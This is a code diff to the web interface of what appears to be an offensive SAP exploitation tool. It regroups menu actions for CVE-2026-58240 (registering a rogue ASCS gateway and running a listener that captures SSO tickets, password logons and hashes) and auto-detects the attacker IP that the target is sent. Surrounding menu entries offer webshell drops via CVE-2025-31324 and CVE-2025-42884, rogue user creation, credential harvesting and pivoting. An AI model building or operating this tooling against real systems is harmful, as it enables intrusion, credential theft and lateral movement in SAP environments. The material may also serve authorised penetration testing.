@@ -1491,11 +1491,6 @@ body {
       <div class="ctx-item" data-action="create_user_betrusted">&#128272; Create User (10KBLAZE Full Chain)</div>
       <div class="write-op ctx-item" data-action="set_attacker_ip" title="Override the attacker IP that 10KBLAZE / betrusted injects into the Gateway trust list.  Only needed when SAPMAP runs behind a SNAT'ing router (VPN / Docker-bridge / off-subnet host) — the auto-detect returns your LOCAL IP, but the GW sees the SNAT'd apparent source IP and the trust check fails even on a vulnerable kernel.  Set this to the IP the TARGET sees you as.">&#128269; Set 10KBLAZE Attacker IP (NAT override)&hellip;</div>
       <div class="write-op ctx-item" data-action="set_gw_source_ip" title="Pin the source IP declared as the GW SAPXPG F_SAP_INIT ncpic_lu (what the gateway's reginfo matches registrations against).  DISTINCT from the 10KBLAZE attacker IP above — that one feeds the MS-betrusted trust list.  Needed when the GW SAPXPG exploit is tunnelled through a SAProuter/NAT: the gateway sees the router's IP as the peer, so the auto-detected LOCAL IP won't match a router-pinned reginfo — F_SAP_INIT silently fails and Step 3 hangs.  Set this to the gateway-visible IP (usually the SAProuter's own IP).  Blank = auto-detect (correct for a direct connection).">&#128272; Set GW Source IP (SAProuter/NAT)&hellip;</div>
-      <div class="ctx-item" data-action="exploit_cve_58240_register">&#9889; CVE-2026-58240 — Register Rogue ASCS Gateway</div>
-      <div class="ctx-item" data-action="exploit_cve_58240_capture_start" title="Arm the ASCS_GW capture listener on the advertised rogue port WITHOUT re-firing the write. Read-only w.r.t. the target — it only receives: captured MYSAPSSO2 tickets land in the Tickets panel, captured password logons / hashes in the node credential list. Interception depends on topology (a single-PAS system may have no subscriber to steer traffic through the rogue gateway).">&#127911; Arm ASCS_GW Capture Listener</div>
-      <div class="ctx-item" data-action="exploit_cve_58240_capture_status" title="Show whether the capture listener is running, where it is bound, and how many forwarded frames / MYSAPSSO2 tickets / password logons / hashes it has caught (counts + non-secret metadata only).">&#128269; ASCS_GW Capture Status</div>
-      <div class="ctx-item" data-action="exploit_cve_58240_capture_stop" title="Stop the ASCS_GW capture listener and report final counts.">&#9209; Stop ASCS_GW Capture Listener</div>
-      <div class="ctx-item" data-action="exploit_cve_58240_unregister">&#128245; Unregister Rogue ASCS Gateway (cleanup)</div>
       <div class="ctx-item" data-action="create_user_java">&#128100; Create User (Java UME)</div>
       <div class="ctx-item" data-action="exploit_cve_31324_drop">&#128272; CVE-2025-31324 — Drop JSP Webshell</div>
       <div class="ctx-item" data-action="exploit_cve_42884_drop" title="Drop a JSP webshell via one CVE-2025-42884 blind fire.  Writes the tiny (838 B) JSP to the derived irj/root with a single PowerShell -EncodedCommand WriteAllBytes, then verifies it over HTTP.  Afterwards the OS Command Terminal, File Browser and Create-User (Java UME) all work with CAPTURED output through that webshell.  Windows targets only (the single-shot write is Windows-specific).  Remember to remove the file when done.">&#128272; CVE-2025-42884 — Drop JSP Webshell</div>
@@ -1533,6 +1528,26 @@ body {
       <div class="ctx-item" data-action="pivot_colocated">&#128640; Pivot to Co-located (Gateway, then OS Secure-Store harvest)</div>
       <div class="ctx-item" data-action="harvest_btp_creds">&#9729; Harvest BTP Credentials (lateral to cloud)</div>
       <div class="ctx-item" data-action="verify_pp_impersonation">&#127919; Verify PP Impersonation (Live Probe)</div>
+    </div>
+  </div>
+  <!-- CVE-2026-58240 Rogue ASCS Gateway submenu — the full workflow for
+       this one CVE in a single flyout: register the rogue gateway, run
+       the capture-listener lifecycle (arm / status / stop), then clean
+       up (unregister).  Pulled out of the crowded Exploitation submenu
+       (issues #393/#394 follow-up).  Each item keeps its own `hidden`
+       gate (register + capture need a prior "Check MS ASCS_GW rogue
+       reg." that recognised the opcode family; unregister needs an
+       actual registration), and showCtxMenu collapses the whole group
+       when none of its items are actionable — so this flyout only
+       appears once a 58240 check has flagged the target. -->
+  <div class="ctx-group write-op">
+    <div class="ctx-item">&#128272; CVE-2026-58240 — Rogue ASCS Gateway</div>
+    <div class="ctx-sub">
+      <div class="ctx-item" data-action="exploit_cve_58240_register">&#9889; CVE-2026-58240 — Register Rogue ASCS Gateway</div>
+      <div class="ctx-item" data-action="exploit_cve_58240_capture_start" title="Arm the ASCS_GW capture listener on the advertised rogue port WITHOUT re-firing the write. Read-only w.r.t. the target — it only receives: captured MYSAPSSO2 tickets land in the Tickets panel, captured password logons / hashes in the node credential list. Interception depends on topology (a single-PAS system may have no subscriber to steer traffic through the rogue gateway).">&#127911; Arm ASCS_GW Capture Listener</div>
+      <div class="ctx-item" data-action="exploit_cve_58240_capture_status" title="Show whether the capture listener is running, where it is bound, and how many forwarded frames / MYSAPSSO2 tickets / password logons / hashes it has caught (counts + non-secret metadata only).">&#128269; ASCS_GW Capture Status</div>
+      <div class="ctx-item" data-action="exploit_cve_58240_capture_stop" title="Stop the ASCS_GW capture listener and report final counts.">&#9209; Stop ASCS_GW Capture Listener</div>
+      <div class="ctx-item" data-action="exploit_cve_58240_unregister">&#128245; Unregister Rogue ASCS Gateway (cleanup)</div>
     </div>
   </div>
   <!-- Cloud Connector submenu (visible only when SCC is on same host) -->
@@ -10222,10 +10237,20 @@ async function ctxAction(action) {
         showToast('Run "CVE-2026-58240 — Check MS ASCS_GW rogue reg." first — opcode family status unknown', 'warn');
         break;
       }
+      // Auto-detect the attacker IP to advertise.  Prefer the ROUTE-AWARE
+      // local IP toward THIS target (correct on multi-homed / VPN hosts,
+      // honours a per-node 10KBLAZE override), fall back to the page-load
+      // localIp, then the deliberate dead-end 127.0.0.1.
+      let suggestedIp = '';
+      try {
+        const s = await api('GET', `node/${sid}/suggested_attacker_ip`);
+        if (s && s.ok) suggestedIp = (s.attacker_ip || '').trim();
+      } catch (_) {}
+      const ipDefault = suggestedIp || localIp || '127.0.0.1';
       const attacker_ip = prompt(
         'Attacker IP to advertise as the rogue ASCS gateway '
-        + '(leave 127.0.0.1 for a dead-end host):',
-        '127.0.0.1');
+        + '(auto-detected local IP — set 127.0.0.1 for a dead-end host):',
+        ipDefault);
       if (attacker_ip === null) break;
       const rogue_port = prompt(
         'Fake ASCS gateway port:', '31337');
